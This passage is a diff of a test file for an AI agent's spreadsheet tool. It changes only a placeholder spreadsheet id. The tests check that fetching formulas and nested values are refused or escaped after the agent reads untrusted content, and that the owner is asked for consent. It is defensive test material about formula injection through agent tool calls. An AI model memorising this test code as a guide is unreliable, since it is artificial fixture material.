-    ['write', { action: 'write' as const, spreadsheet_id: 'sid', range: 'Sheet1!B2:C3', values: nested }],
-    ['append', { action: 'append' as const, spreadsheet_id: 'sid', range: 'Log!A1', values: nested }],
+    ['write', { action: 'write' as const, spreadsheet_id: 'Sid_0123456789', range: 'Sheet1!B2:C3', values: nested }],
+    ['append', { action: 'append' as const, spreadsheet_id: 'Sid_0123456789', range: 'Log!A1', values: nested }],
   ])('refuses a formula one level deeper in a %s after outside content, before asking and before sending', async (_action, input) => {
     const a = agent('sawUntrustedData', 'as-formulas');
     const result = await createSheetsTool(auth).handler(input as never, a);
@@ -786,9 +786,9 @@ describe('values that are not rows of cells', () => {
 
   it('refuses the same shape before any outside content too, and for anyone the owner let in', async () => {
     const before = agent('none', 'confirm');
-    expect(await createSheetsTool(auth).handler({ action: 'append', spreadsheet_id: 'sid', range: 'A1', values: nested } as never, before)).toMatch(/^Error: Each cell/);
+    expect(await createSheetsTool(auth).handler({ action: 'append', spreadsheet_id: 'Sid_0123456789', range: 'A1', values: nested } as never, before)).toMatch(/^Error: Each cell/);
     const helper = agent('sawUntrustedData', 'as-text', null);
-    expect(await createSheetsTool(auth).handler({ action: 'write', spreadsheet_id: 'sid', range: 'A1', values: nested } as never, helper)).toMatch(/^Error: Each cell/);
+    expect(await createSheetsTool(auth).handler({ action: 'write', spreadsheet_id: 'Sid_0123456789', range: 'A1', values: nested } as never, helper)).toMatch(/^Error: Each cell/);
     expect(mockFetch).not.toHaveBeenCalled();
   });
 
@@ -796,7 +796,7 @@ describe('values that are not rows of cells', () => {
     const a = agent('sawUntrustedData', 'as-text');
     mockFetch.mockResolvedValueOnce(APPENDED);
     const values = [['Name', 30, true, false, null, FETCHING]];
-    const result = await createSheetsTool(auth).handler({ action: 'append', spreadsheet_id: 'sid', range: 'Log!A1', values }, a);
+    const result = await createSheetsTool(auth).handler({ action: 'append', spreadsheet_id: 'Sid_0123456789', range: 'Log!A1', values }, a);
     expect(result).toContain('appended');
     expect(asked(a).consent).toBe('formula');
     expect(sentValues()).toEqual([['Name', 30, true, false, null, `'${FETCHING}`]]);
